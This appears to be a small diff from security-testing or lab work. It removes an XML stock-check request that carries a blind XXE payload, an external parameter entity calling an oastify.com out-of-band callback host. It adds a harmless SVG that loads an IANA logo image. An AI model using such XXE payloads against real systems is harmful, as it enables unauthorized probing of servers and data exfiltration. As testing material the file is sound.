@@ -1,3 +1,4 @@
-<?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE test [ <!ENTITY % xxe SYSTEM "8mvp2nfdaql7io7xa2q38lq3buhl5et3.oastify.com"> %xxe; ]>
-<stockCheck><productId>3;</productId><storeId>1</storeId></stockCheck>
+<svg width="200" height="200"
+  xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
+  <image xlink:href="https://www.iana.org/_img/2022/iana-logo-header.svg" height="200" width="200"/>
+</svg>
